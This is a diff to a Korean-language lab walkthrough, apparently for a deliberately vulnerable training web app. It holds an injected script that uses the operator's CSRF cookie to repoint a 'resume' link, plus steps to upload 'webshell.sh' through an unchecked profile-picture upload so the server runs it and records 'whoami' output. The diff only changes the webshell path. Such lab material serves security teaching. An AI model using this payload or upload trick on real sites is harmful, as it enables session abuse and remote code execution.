@@ -111,7 +111,7 @@ function c(n){var m=document.cookie.match('(^|;)\\s*'+n+'\\s*=\\s*([^;]+)');retu
 fetch('/operator/links/',{method:'POST',
   headers:{'Content-Type':'application/x-www-form-urlencoded','X-CSRFToken':c('csrftoken')},
   credentials:'same-origin',
-  body:'key=resume&url='+encodeURIComponent('/uploads/run/webshell.sh')});
+  body:'key=resume&url='+encodeURIComponent('/media/avatars/webshell.sh')});
 </script>
 ```
 
@@ -119,7 +119,7 @@ fetch('/operator/links/',{method:'POST',
 
 **기대 결과:**
 - `/operator/audit/` 에 `link_change`(actor=operator) 기록.
-- 메인 페이지 `resume` 링크 주소가 `/uploads/run/webshell.sh` 로 바뀜.
+- 메인 페이지 `resume` 링크 주소가 `/media/avatars/webshell.sh` 로 바뀜.
 
 **왜 되나요?** 운영자 브라우저가 쿠키를 자동으로 붙여 보내고(그래서 HttpOnly 여도 됨),
 CSRF 토큰도 같은 사이트 스크립트가 `csrftoken` 쿠키에서 읽어 넣기 때문이다.
@@ -136,7 +136,7 @@ CSRF 토큰도 같은 사이트 스크립트가 `csrftoken` 쿠키에서 읽어 
 **방법:**
 1. 운영자 로그인 → **프로필 사진 업로드**에서 `attack/webshell.sh` 를 올린다
    (확장자 검증이 없어 그대로 저장됨).
-2. 브라우저로 `/uploads/run/webshell.sh` 에 접속(또는 레벨 4 로 바뀐 `resume` 링크 클릭).
+2. 브라우저로 `/media/avatars/webshell.sh` 에 접속(또는 레벨 4 로 바뀐 `resume` 링크 클릭).
 
 **기대 결과:** 서버가 그 스크립트를 **실행**하고, `shared/uploads/_evidence/` 에
 `pwned_*.txt` 같은 증거 파일이 생긴다. `whoami` 결과(실행 계정)도 남는다.
